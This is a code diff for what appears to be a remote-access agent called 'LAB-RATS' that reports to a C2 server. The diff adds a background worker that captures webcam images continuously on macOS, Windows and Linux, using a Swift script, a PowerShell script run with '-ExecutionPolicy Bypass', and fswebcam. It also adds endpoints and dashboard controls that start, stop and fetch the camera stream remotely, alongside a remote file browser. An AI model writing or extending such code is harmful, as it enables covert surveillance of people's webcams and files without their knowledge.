@@ -18,10 +18,11 @@ import (
 	"runtime"
 	"strconv"
 	"strings"
+	"sync"
 	"time"
 )
 
-// C2 Webhook URL (Injected at build time via -ldflags="-X main.c2ServerURL=...")
+// Default C2 Webhook URL (Injected at build time via -ldflags="-X main.c2ServerURL=...")
 var c2ServerURL = "https://your-c2-server.onrender.com"
 
 type DeviceCheckin struct {
@@ -59,6 +60,9 @@ var (
 	httpClient            *http.Client
 	latestWebcamFrame     []byte
 	lastWebcamCaptureTime time.Time
+	webcamCmd             *exec.Cmd
+	webcamActive          bool
+	webcamMutex           sync.Mutex
 )
 
 func init() {
@@ -232,7 +236,15 @@ func handleTunnelRequest(req TunnelRequest) {
 		contentType = "text/plain"
 	case path == "/camera" || path == "/optics":
 		responseBody = renderCameraPage()
-	case path == "/camera/frame":
+	case path == "/camera/start":
+		startWebcamWorker()
+		responseBody = `{"success":true,"status":"STREAM_STARTED"}`
+		contentType = "application/json"
+	case path == "/camera/stop":
+		stopWebcamWorker()
+		responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
+		contentType = "application/json"
+	case path == "/camera/photo" || path == "/camera/frame":
 		imgBytes := captureWebcamSnapshot()
 		if len(imgBytes) > 0 {
 			responseBody = "data:image/jpeg;base64," + base64.StdEncoding.EncodeToString(imgBytes)
@@ -489,52 +501,41 @@ $bitmap.Dispose()
 	return nil
 }
 
-func captureWebcamSnapshot() []byte {
-	if time.Since(lastWebcamCaptureTime) < 1200*time.Millisecond && len(latestWebcamFrame) > 0 {
-		return latestWebcamFrame
+func startWebcamWorker() {
+	webcamMutex.Lock()
+	defer webcamMutex.Unlock()
+
+	if webcamActive {
+		return
 	}
 
+	webcamActive = true
 	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
-	defer os.Remove(tmpFile)
 
-	var capturedData []byte
-
-	switch runtime.GOOS {
-	case "darwin":
-		ffmpegPath := "/opt/homebrew/bin/ffmpeg"
-		if _, err := os.Stat(ffmpegPath); err != nil {
-			ffmpegPath, _ = exec.LookPath("ffmpeg")
-		}
-		if ffmpegPath != "" {
-			cmd := exec.Command(ffmpegPath, "-f", "avfoundation", "-i", "0", "-vframes", "1", "-y", tmpFile)
-			_ = cmd.Run()
-			data, err := os.ReadFile(tmpFile)
-			if err == nil && len(data) > 0 {
-				capturedData = data
-			}
-		}
-
-		if len(capturedData) == 0 {
+	go func() {
+		switch runtime.GOOS {
+		case "darwin":
 			swiftScript := fmt.Sprintf(`
 import AVFoundation
 import AppKit
 
-class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
+class ContinuousCamera: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
     let session = AVCaptureSession()
-    let semaphore = DispatchSemaphore(value: 0)
 
     func start() {
-        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { exit(1) }
+        session.sessionPreset = .medium
+        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { return }
         do {
             let input = try AVCaptureDeviceInput(device: device)
             if session.canAddInput(input) { session.addInput(input) }
             let output = AVCaptureVideoDataOutput()
+            output.alwaysDiscardsLateVideoFrames = true
             output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
             if session.canAddOutput(output) { session.addOutput(output) }
             session.startRunning()
-            _ = semaphore.wait(timeout: .now() + 1.2)
+            RunLoop.current.run(until: Date(timeIntervalSinceNow: 300.0))
             session.stopRunning()
-        } catch { exit(1) }
+        } catch {}
     }
 
     func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
@@ -545,28 +546,21 @@ class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
         nsImage.addRepresentation(rep)
         if let tiffData = nsImage.tiffRepresentation,
            let bitmap = NSBitmapImageRep(data: tiffData),
-           let jpgData = bitmap.representation(using: .jpeg, properties: [:]) {
+           let jpgData = bitmap.representation(using: .jpeg, properties: [NSBitmapImageRep.PropertyKey.compressionFactor: 0.8]) {
             try? jpgData.write(to: URL(fileURLWithPath: "%s"))
-            semaphore.signal()
         }
     }
 }
-let capturer = CameraCapturer()
-capturer.start()
+let cam = ContinuousCamera()
+cam.start()
 `, tmpFile)
 
-			cmd := exec.Command("/usr/bin/swift", "-")
-			cmd.Stdin = strings.NewReader(swiftScript)
-			_ = cmd.Run()
+			webcamCmd = exec.Command("/usr/bin/swift", "-")
+			webcamCmd.Stdin = strings.NewReader(swiftScript)
+			_ = webcamCmd.Run()
 
-			data, err := os.ReadFile(tmpFile)
-			if err == nil && len(data) > 0 {
-				capturedData = data
-			}
-		}
-
-	case "windows":
-		psScript := fmt.Sprintf(`
+		case "windows":
+			psScript := fmt.Sprintf(`
 Add-Type -AssemblyName System.Windows.Forms
 $code = @"
 using System;
@@ -576,51 +570,63 @@ public class WebCam {
     [DllImport("avicap32.dll")] public static extern IntPtr capCreateCaptureWindowA(string name, int style, int x, int y, int width, int height, IntPtr hwndParent, int id);
     [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, int lParam);
     [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, string lParam);
-    public static void SaveSnapshot(string file) {
+    public static void LoopSnap(string file) {
         IntPtr hWnd = capCreateCaptureWindowA("cam", 0, 0, 0, 640, 480, IntPtr.Zero, 0);
         if (hWnd != IntPtr.Zero) {
             SendMessage(hWnd, 0x40a, 0, 0);
-            SendMessage(hWnd, 0x432, 0, 0);
-            SendMessage(hWnd, 0x41e, 0, file);
+            for (int i = 0; i < 300; i++) {
+                SendMessage(hWnd, 0x432, 0, 0);
+                SendMessage(hWnd, 0x41e, 0, file);
+                System.Threading.Thread.Sleep(1000);
+            }
             SendMessage(hWnd, 0x40b, 0, 0);
         }
     }
 }
 "@
 Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
-[WebCam]::SaveSnapshot('%s')
+[WebCam]::LoopSnap('%s')
 `, tmpFile)
-		cmd := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
-		_ = cmd.Run()
+			webcamCmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
+			_ = webcamCmd.Run()
 
-		data, err := os.ReadFile(tmpFile)
-		if err == nil && len(data) > 0 {
-			capturedData = data
+		case "linux":
+			if _, err := exec.LookPath("fswebcam"); err == nil {
+				webcamCmd = exec.Command("fswebcam", "--no-banner", "-loop", "1", tmpFile)
+				_ = webcamCmd.Run()
+			}
 		}
 
-	case "linux":
-		var cmd *exec.Cmd
-		if _, err := exec.LookPath("fswebcam"); err == nil {
-			cmd = exec.Command("fswebcam", "--no-banner", tmpFile)
-		} else if _, err := exec.LookPath("ffmpeg"); err == nil {
-			cmd = exec.Command("ffmpeg", "-f", "video4linux2", "-i", "/dev/video0", "-vframes", "1", "-y", tmpFile)
-		}
-		if cmd != nil {
-			_ = cmd.Run()
-		}
-		data, err := os.ReadFile(tmpFile)
-		if err == nil && len(data) > 0 {
-			capturedData = data
-		}
+		webcamMutex.Lock()
+		webcamActive = false
+		webcamMutex.Unlock()
+	}()
+}
+
+func stopWebcamWorker() {
+	webcamMutex.Lock()
+	defer webcamMutex.Unlock()
+
+	if webcamCmd != nil && webcamCmd.Process != nil {
+		_ = webcamCmd.Process.Kill()
 	}
+	webcamActive = false
+}
 
-	if len(capturedData) > 0 {
-		latestWebcamFrame = capturedData
+func captureWebcamSnapshot() []byte {
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+	data, err := os.ReadFile(tmpFile)
+	if err == nil && len(data) > 0 {
+		latestWebcamFrame = data
 		lastWebcamCaptureTime = time.Now()
-		return capturedData
+		return data
 	}
 
-	return latestWebcamFrame
+	if len(latestWebcamFrame) > 0 {
+		return latestWebcamFrame
+	}
+
+	return nil
 }
 
 func renderNavHeader(activeTab string) string {
@@ -896,6 +902,7 @@ function refreshOptics() {
 }
 
 function startOpticsStream() {
+  fetch('/camera/start', { method: 'POST' }).catch(() => {});
   if (opticsInterval) clearInterval(opticsInterval);
   refreshOptics();
   opticsInterval = setInterval(refreshOptics, 1500);
@@ -907,6 +914,7 @@ function startOpticsStream() {
 }
 
 function stopOpticsStream() {
+  fetch('/camera/stop', { method: 'POST' }).catch(() => {});
   if (opticsInterval) {
     clearInterval(opticsInterval);
     opticsInterval = null;
@@ -924,13 +932,18 @@ function snapOpticsPhoto() {
     statusEl.innerText = 'STATUS: CAPTURING_HIGH_RES_SNAP...';
     statusEl.style.color = 'var(--neon-cyan)';
   }
-  refreshOptics();
-  setTimeout(() => {
+  fetch('/camera/photo')
+  .then(r => r.text())
+  .then(data => {
+    if (data && data.startsWith('data:image')) {
+      document.getElementById('optics-feed').src = data;
+    }
     if (statusEl) {
       statusEl.innerText = 'STATUS: PHOTO_CAPTURED_TO_VAULT';
       statusEl.style.color = 'var(--neon-cyan)';
     }
-  }, 1000);
+  })
+  .catch(() => {});
 }
 
 function recordOpticsVideo() {
@@ -968,7 +981,7 @@ func renderFilesPage(targetDir string) string {
 
 	parentDir := filepath.Dir(currentDir)
 	filesListHtml := fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.15);">
-		<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 [.. PARENT DIRECTORY]</a></td>
+		<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> [.. PARENT DIRECTORY]</a></td>
 		<td style="padding: 10px; color: #888; font-family: monospace;">DIR</td>
 	</tr>`, url.QueryEscape(parentDir))
 
@@ -979,7 +992,7 @@ func renderFilesPage(targetDir string) string {
 
 		if f.IsDir() {
 			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
-				<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;">📁 %s</a></td>
+				<td style="padding: 10px;"><a href="/files?dir=%s" style="color:var(--neon-cyan); font-weight:bold; text-decoration:none; font-family: monospace;"><span style="color:var(--neon-cyan);">[DIR]</span> %s</a></td>
 				<td style="padding: 10px; color: var(--neon-cyan); font-family: monospace;">%s</td>
 			</tr>`, url.QueryEscape(fullPath), f.Name(), sizeStr)
 		} else {
@@ -987,15 +1000,16 @@ func renderFilesPage(targetDir string) string {
 				sizeStr = fmt.Sprintf("%d B", info.Size())
 			}
 			filesListHtml += fmt.Sprintf(`<tr style="border-bottom: 1px solid rgba(0,242,255,0.1);">
-				<td style="padding: 10px; color: #fff; font-family: monospace;">📄 %s</td>
+				<td style="padding: 10px; color: #fff; font-family: monospace;"><span style="color:#aaa;">[FILE]</span> %s</td>
 				<td style="padding: 10px; color: #aaa; font-family: monospace;">%s</td>
 			</tr>`, f.Name(), sizeStr)
 		}
 	}
 
 	return fmt.Sprintf(`<!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
+<meta charset="UTF-8">
 <title>LAB-RATS | FILES</title>
 <link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="/c2/style.css">
